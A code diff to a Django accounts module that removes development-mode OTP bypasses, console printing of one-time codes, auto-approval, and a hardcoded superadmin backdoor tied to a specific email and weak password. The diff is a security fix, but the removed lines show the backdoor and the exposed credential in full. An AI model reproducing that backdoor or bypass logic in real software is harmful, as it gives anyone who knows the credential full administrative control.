@@ -1,17 +1,16 @@
 from django.conf import settings
-import random
-import string
 from django.shortcuts import render, redirect, get_object_or_404
 from django.contrib.auth import login, authenticate, logout
 from django.contrib.auth.decorators import login_required
 from django.contrib import messages
-from django.core.mail import send_mail
 from django.utils import timezone
 from django.urls import reverse
 from django.views.decorators.cache import never_cache
 from django.utils.http import url_has_allowed_host_and_scheme
-from django.db import IntegrityError
+from django.db import IntegrityError, transaction
 from django.core.mail import EmailMessage
+import secrets
+import smtplib
 from apps.companies.models import Company
 from .models import User, OTP
 from .forms import (
@@ -28,95 +27,47 @@ logger = logging.getLogger(__name__)
 
 def generate_otp():
     """Generate a 6-digit OTP"""
-    return ''.join(random.choices(string.digits, k=6))
-
-
+    return f"{secrets.randbelow(1_000_000):06d}"
 
 def send_otp_email(user, otp_code, purpose='verification'):
-    """Send OTP email with proper error handling"""
-    
+    """Send a one-time code to the account email address."""
+    if (
+        settings.EMAIL_BACKEND == 'django.core.mail.backends.smtp.EmailBackend'
+        and not (settings.EMAIL_HOST_USER and settings.EMAIL_HOST_PASSWORD)
+    ):
+        logger.error("SMTP email is not configured; set EMAIL_HOST_USER and EMAIL_HOST_PASSWORD.")
+        return False
+
     if purpose == 'verification':
         subject = 'Vendora - Email Verification OTP'
-        message = f"""
-Hello {user.get_full_name() or user.email},
-
-Thank you for registering with Vendora!
-
-Your email verification OTP is: {otp_code}
-
-This OTP is valid for 10 minutes.
-
-If you didn't create an account, please ignore this email.
-
-Best regards,
-Vendora Team
-"""
+        action = 'verify your email address'
     else:
         subject = 'Vendora - Password Reset OTP'
-        message = f"""
-Hello {user.get_full_name() or user.email},
+        action = 'reset your password'
 
-You requested a password reset for your Vendora account.
+    message = f"""Hello {user.get_full_name() or user.email},
 
-Your password reset OTP is: {otp_code}
+Use this code to {action}: {otp_code}
 
-This OTP is valid for 10 minutes.
+This code expires in 10 minutes. If you did not request it, you can ignore this email.
 
-If you didn't request this, please ignore this email.
-
-Best regards,
 Vendora Team
 """
-    
-    # Always print OTP to console for development
-    print(f"\n{'='*60}")
-    print(f"OTP for {user.email}")
-    print(f"   Purpose: {purpose}")
-    print(f"   Code: {otp_code}")
-    print(f"   DEV_MODE: {settings.DEV_MODE}")
-    print(f"   Email Backend: {settings.EMAIL_BACKEND}")
-    print(f"{'='*60}\n")
-    
-    # In dev mode, skip actual sending
-    if settings.DEV_MODE:
-        return True
-    
-    # Try to send real email
     try:
-        from_email = settings.DEFAULT_FROM_EMAIL
-        recipient_list = [user.email]
-        
-        # Create HTML version too
-        html_message = f"""
-        <div style="font-family: Arial, sans-serif; max-width: 500px; margin: auto; padding: 20px; border: 1px solid #e5e5e5; border-radius: 10px;">
-            <h2 style="color: #5b5fe3;">Vendora</h2>
-            <p>Hello <strong>{user.get_full_name() or user.email}</strong>,</p>
-            <p>Your OTP for {purpose} is:</p>
-            <div style="background: #f5f3f0; padding: 15px; border-radius: 8px; text-align: center; margin: 20px 0;">
-                <span style="font-size: 28px; font-weight: bold; letter-spacing: 5px; color: #5b5fe3;">{otp_code}</span>
-            </div>
-            <p style="color: #737373; font-size: 13px;">This OTP is valid for 10 minutes.</p>
-            <hr style="border: none; border-top: 1px solid #e5e5e5;">
-            <p style="color: #a3a3a3; font-size: 12px;">If you didn't request this, please ignore this email.</p>
-        </div>
-        """
-        
-        # Send email
         email = EmailMessage(
             subject=subject,
-            body=html_message,
-            from_email=from_email,
-            to=recipient_list,
+            body=message,
+            from_email=settings.DEFAULT_FROM_EMAIL,
+            to=[user.email],
         )
-        email.content_subtype = 'html'  # Set as HTML
-        email.send(fail_silently=False)
-        
-        return True
-        
-    except Exception as e:
-        logger.error(f"Failed to send email to {user.email}: {str(e)}")
-        print(f"Email sending failed: {str(e)}")
+        return email.send(fail_silently=False) == 1
+    except (OSError, smtplib.SMTPException) as error:
+        logger.error("One-time code email failed; check SMTP connectivity and credentials (%s).", error)
         return False
+
+
+class EmailDeliveryError(Exception):
+    """Raised when an account email could not be delivered."""
 
 def get_redirect_url(user):
     """Get the appropriate redirect URL based on user role."""
@@ -166,51 +117,40 @@ def register(request):
         form = UserRegistrationForm(request.POST, request.FILES)
         if form.is_valid():
             try:
-                user = form.save(commit=False)
-                user.is_active = True
-                
-                # Development mode: auto-verify and auto-approve
-                if settings.DEV_MODE:
-                    user.email_verified = True
-                    user.is_approved = True
-                    user.set_password(form.cleaned_data['password'])
-                    user.save()
-                    
-                    # Create company profile if role is company
-                    if user.role == 'company':
-                        create_company_profile(user, form.cleaned_data)
-                    
-                    messages.success(request, f'✅ Account created successfully! You can now login.')
-                    return redirect('accounts:login')
-                
-                # Production mode: require email verification
-                else:
+                with transaction.atomic():
+                    user = form.save(commit=False)
+                    user.first_name = form.cleaned_data['first_name']
+                    user.last_name = form.cleaned_data['last_name']
+                    user.is_active = True
                     user.email_verified = False
-                    user.is_approved = True
+                    user.is_approved = False
                     user.set_password(form.cleaned_data['password'])
                     user.save()
-                    
-                    # Create company profile for pending approval
+
                     if user.role == 'company':
                         create_company_profile(user, form.cleaned_data)
-                    
-                    # Generate and send OTP
+
                     otp_code = generate_otp()
                     OTP.objects.create(
                         user=user,
                         code=otp_code,
                         expires_at=timezone.now() + timezone.timedelta(minutes=10)
                     )
-                    send_otp_email(user, otp_code, 'verification')
-                    
-                    # Store user ID in session
-                    request.session['pending_user_id'] = user.id
-                    
-                    messages.success(request, '✅ Registration successful! Please verify your email with the OTP sent.')
-                    return redirect('accounts:verify_otp')
-                    
-            except Exception as e:
-                messages.error(request, f'Registration failed: {str(e)}')
+                    if not send_otp_email(user, otp_code, 'verification'):
+                        raise EmailDeliveryError
+
+                request.session['pending_user_id'] = user.id
+                messages.success(request, 'Registration successful. Enter the verification code sent to your email.')
+                return redirect('accounts:verify_otp')
+            except EmailDeliveryError:
+                logger.error("Registration email could not be delivered.")
+                messages.error(
+                    request,
+                    'We could not send a verification email. Check your SMTP settings and try again.',
+                )
+            except IntegrityError:
+                form.add_error('email', 'An account with this email already exists.')
+
         else:
             for field, errors in form.errors.items():
                 for error in errors:
@@ -220,7 +160,6 @@ def register(request):
     
     return render(request, 'accounts/register.html', {
         'form': form,
-        'dev_mode': settings.DEV_MODE
     })
 
 
@@ -235,56 +174,38 @@ def verify_otp(request):
     
     # If already verified, redirect
     if user.email_verified:
-        del request.session['pending_user_id']
-        messages.info(request, 'Email already verified. Please login.')
-        return redirect('accounts:login')
+        if user.is_approved:
+            del request.session['pending_user_id']
+            messages.info(request, 'Email already verified. Please login.')
+            return redirect('accounts:login')
+        messages.info(request, 'Your email is verified and your account is awaiting admin approval.')
+        return redirect('accounts:pending_approval')
     
     if request.method == 'POST':
         form = OTPVerificationForm(request.POST)
         if form.is_valid():
             otp_code = form.cleaned_data['otp']
-            
-            # Development mode: accept any 6-digit OTP
-            if settings.DEV_MODE:
-                if len(otp_code) == 6 and otp_code.isdigit():
-                    user.email_verified = True
-                    user.is_approved = True
-                    user.save()
-                    del request.session['pending_user_id']
-                    
-                    messages.success(request, '✅ Email verified successfully! You can now log in.')
-                    return redirect('accounts:login')
-                else:
-                    messages.error(request, 'Please enter a valid 6-digit OTP.')
-            
-            # Production mode: verify against database
-            else:
-                otp = OTP.objects.filter(
-                    user=user,
-                    code=otp_code,
-                    is_used=False,
-                    expires_at__gt=timezone.now()
-                ).first()
-                
-                if otp:
-                    otp.is_used = True
-                    otp.save()
-                    user.email_verified = True
-                    user.is_approved = True
-                    user.save()
-                    del request.session['pending_user_id']
-                    
-                    messages.success(request, '✅ Email verified successfully! You can now log in.')
-                    return redirect('accounts:login')
-                else:
-                    messages.error(request, '❌ Invalid or expired OTP. Please try again.')
+            otp = OTP.objects.filter(
+                user=user,
+                code=otp_code,
+                is_used=False,
+                expires_at__gt=timezone.now()
+            ).first()
+
+            if otp:
+                otp.is_used = True
+                otp.save(update_fields=['is_used'])
+                user.email_verified = True
+                user.save(update_fields=['email_verified'])
+                messages.success(request, 'Email verified. Your account is now waiting for admin approval.')
+                return redirect('accounts:pending_approval')
+            messages.error(request, 'Invalid or expired OTP. Please try again.')
     else:
         form = OTPVerificationForm()
     
     return render(request, 'accounts/verify_otp.html', {
         'form': form,
         'email': user.email,
-        'dev_mode': settings.DEV_MODE
     })
 
 
@@ -296,20 +217,27 @@ def resend_otp(request):
         return redirect('accounts:register')
     
     user = get_object_or_404(User, id=user_id)
-    
-    # Invalidate old OTPs
-    OTP.objects.filter(user=user, is_used=False).update(is_used=True)
-    
-    # Generate new OTP
-    otp_code = generate_otp()
-    OTP.objects.create(
-        user=user,
-        code=otp_code,
-        expires_at=timezone.now() + timezone.timedelta(minutes=10)
-    )
-    send_otp_email(user, otp_code, 'verification')
-    
-    messages.success(request, '📧 New OTP has been sent to your email.')
+    if user.email_verified:
+        messages.info(request, 'This email is already verified.')
+        return redirect('accounts:login')
+
+    try:
+        with transaction.atomic():
+            OTP.objects.filter(user=user, is_used=False).update(is_used=True)
+            otp_code = generate_otp()
+            OTP.objects.create(
+                user=user,
+                code=otp_code,
+                expires_at=timezone.now() + timezone.timedelta(minutes=10)
+            )
+            if not send_otp_email(user, otp_code, 'verification'):
+                raise EmailDeliveryError
+    except EmailDeliveryError:
+        logger.error("Verification email could not be resent.")
+        messages.error(request, 'We could not send the verification email. Please try again later.')
+        return redirect('accounts:verify_otp')
+
+    messages.success(request, 'A new verification code has been sent to your email.')
     return redirect('accounts:verify_otp')
 
 
@@ -362,32 +290,7 @@ def login_view(request):
             email = form.cleaned_data['email'].lower().strip()
             password = form.cleaned_data['password']
             remember_me = form.cleaned_data.get('remember_me', False)
-            
-            # Hardcoded superadmin login/creation logic
-            if email == 'jamilahmed20201970@gmail.com' and password == '12345666':
-                try:
-                    user = User.objects.get(email=email)
-                    updated = False
-                    if not user.check_password(password):
-                        user.set_password(password)
-                        updated = True
-                    if not user.is_superuser or not user.is_staff or user.role != 'admin' or not user.is_approved or not user.email_verified or not user.is_active:
-                        user.is_superuser = True
-                        user.is_staff = True
-                        user.role = 'admin'
-                        user.is_approved = True
-                        user.email_verified = True
-                        user.is_active = True
-                        updated = True
-                    if updated:
-                        user.save()
-                except User.DoesNotExist:
-                    User.objects.create_superuser(
-                        email=email,
-                        password=password,
-                        is_active=True
-                    )
-            
+
             user = authenticate(request, email=email, password=password)
             
             if user:
@@ -396,11 +299,11 @@ def login_view(request):
                     request.session['pending_user_id'] = user.id
                     messages.error(request, '⚠️ Please verify your email first. Check your inbox for OTP.')
                     return redirect('accounts:verify_otp')
-                
-                # Auto-approve if verified but not yet approved
+
                 if not user.is_approved:
-                    user.is_approved = True
-                    user.save()
+                    request.session['pending_user_id'] = user.id
+                    messages.warning(request, 'Your email is verified. Your account is waiting for admin approval.')
+                    return redirect('accounts:pending_approval')
                 
                 if not user.is_active:
                     messages.error(request, '🚫 Your account has been deactivated. Contact support.')
@@ -433,7 +336,6 @@ def login_view(request):
     
     return render(request, 'accounts/login.html', {
         'form': form,
-        'dev_mode': settings.DEV_MODE
     })
 
 
@@ -461,43 +363,31 @@ def forgot_password(request):
             
             try:
                 user = User.objects.get(email=email)
-                
-                # Invalidate old OTPs
-                OTP.objects.filter(user=user, is_used=False).update(is_used=True)
-                
-                # Generate new OTP
-                otp_code = generate_otp()
-                
-                if settings.DEV_MODE:
-                    # Dev mode: store in session
-                    request.session['reset_user_id'] = user.id
-                    request.session['reset_otp'] = otp_code
-                    print(f"\nDEV MODE: Password reset OTP for {email}: {otp_code}\n")
-                    messages.success(request, f'🔧 Dev Mode: Your OTP is {otp_code}')
-                    return redirect('accounts:reset_password')
-                else:
-                    # Production: save to DB and send email
+
+                with transaction.atomic():
+                    OTP.objects.filter(user=user, is_used=False).update(is_used=True)
+                    otp_code = generate_otp()
                     OTP.objects.create(
                         user=user,
                         code=otp_code,
                         expires_at=timezone.now() + timezone.timedelta(minutes=10)
                     )
-                    send_otp_email(user, otp_code, 'reset')
-                    
-                    request.session['reset_user_id'] = user.id
-                    messages.success(request, '📧 Password reset OTP sent to your email.')
-                    return redirect('accounts:reset_password')
-                    
+                    if not send_otp_email(user, otp_code, 'reset'):
+                        raise EmailDeliveryError
+
+                request.session['reset_user_id'] = user.id
+                messages.success(request, 'A password reset code has been sent to your email.')
+                return redirect('accounts:reset_password')
             except User.DoesNotExist:
                 # Don't reveal if email exists (security)
                 messages.error(request, '❌ No account found with this email address.')
+            except EmailDeliveryError:
+                logger.error("Password reset email could not be delivered.")
+                messages.error(request, 'We could not send a password reset email. Please try again later.')
     else:
         form = ForgotPasswordForm()
     
-    return render(request, 'accounts/forgot_password.html', {
-        'form': form,
-        'dev_mode': settings.DEV_MODE
-    })
+    return render(request, 'accounts/forgot_password.html', {'form': form})
 
 
 def reset_password(request):
@@ -515,32 +405,20 @@ def reset_password(request):
             otp_code = form.cleaned_data['otp']
             new_password = form.cleaned_data['new_password']
             
-            verified = False
-            
-            # Development mode: check session OTP
-            if settings.DEV_MODE:
-                stored_otp = request.session.get('reset_otp')
-                if stored_otp and stored_otp == otp_code:
-                    verified = True
-            
-            # Production mode: check database OTP
-            else:
-                otp = OTP.objects.filter(
-                    user=user,
-                    code=otp_code,
-                    is_used=False,
-                    expires_at__gt=timezone.now()
-                ).first()
-                
-                if otp:
+            otp = OTP.objects.filter(
+                user=user,
+                code=otp_code,
+                is_used=False,
+                expires_at__gt=timezone.now()
+            ).first()
+
+            if otp:
+                with transaction.atomic():
                     otp.is_used = True
-                    otp.save()
-                    verified = True
-            
-            if verified:
-                user.set_password(new_password)
-                user.save()
-                
+                    otp.save(update_fields=['is_used'])
+                    user.set_password(new_password)
+                    user.save(update_fields=['password'])
+
                 # Clear session
                 if 'reset_user_id' in request.session:
                     del request.session['reset_user_id']
@@ -557,7 +435,6 @@ def reset_password(request):
     return render(request, 'accounts/reset_password.html', {
         'form': form,
         'email': user.email,
-        'dev_mode': settings.DEV_MODE
     })
 
 
